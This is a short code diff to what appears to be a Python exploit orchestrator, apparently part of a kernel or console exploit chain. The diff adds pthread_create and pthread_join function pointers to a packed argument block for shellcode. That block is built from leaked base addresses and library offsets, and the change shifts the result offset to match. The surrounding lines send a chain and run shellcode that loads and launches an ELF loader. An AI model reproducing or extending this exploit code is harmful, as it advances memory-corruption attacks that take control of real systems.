@@ -755,7 +755,10 @@ class RelapseOrchestrator(RelapseStageMixin):
         # +0x148: fn_lk_socket, +0x150: fn_lk_setsockopt
         args += struct.pack('<Q', self.LK + LK_OFFSETS['socket'])
         args += struct.pack('<Q', self.LK + LK_OFFSETS['setsockopt'])
-        # +0x158: cleanup_ids[]
+        # +0x158: fn_pthread_create, +0x160: fn_pthread_join
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_create'])
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_join'])
+        # +0x168: cleanup_ids[]
         for cid in cleanup_ids:
             args += struct.pack('<I', cid)
         for fd in valid_aio_fds:
@@ -773,7 +776,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         sc_stack_top = _u64(_recv_exact(conn, 8)) + SC_STACK
 
-        result_abs_off = 0x158 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
+        result_abs_off = 0x168 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
         _phase('send_args')
         print(f'[*] Running mega shellcode (cleanup + elfldr load + launch)...')
         time.sleep(0.05)
